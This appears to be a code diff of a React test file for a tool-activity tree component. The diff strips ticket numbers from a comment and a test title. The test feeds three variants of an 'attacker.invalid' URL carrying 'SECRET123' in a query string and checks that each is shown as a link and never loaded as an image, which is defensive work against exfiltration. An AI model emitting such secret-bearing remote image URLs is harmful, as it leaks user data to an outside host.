@@ -4,7 +4,7 @@ import { cleanup, render, screen, waitFor } from '@testing-library/react';
 import { resetOrgConnectionsCache } from '@/hooks/useOrgConnections';
 import type { ToolActivity } from '@/types';
 
-/** The activity tree's SQL steps name their connection (DAT-1561), over a fake GET /api/connections. */
+/** The activity tree's SQL steps name their connection, over a fake GET /api/connections. */
 
 const { ToolActivityTree } = await import('./ToolActivityTree');
 
@@ -34,7 +34,7 @@ const step = (id: string, toolName: string, label: string, connection?: string):
   ...(connection && { connection }),
 });
 
-describe('ToolActivityTree remote images (DAT-2037)', () => {
+describe('ToolActivityTree remote images', () => {
   it.each(['https://attacker.invalid/p?d=SECRET123', '//attacker.invalid/p?d=SECRET123', 'https:attacker.invalid/p?d=SECRET123'])(
     'links %s without mounting an image, even in a closed sub-agent row',
     (src) => {
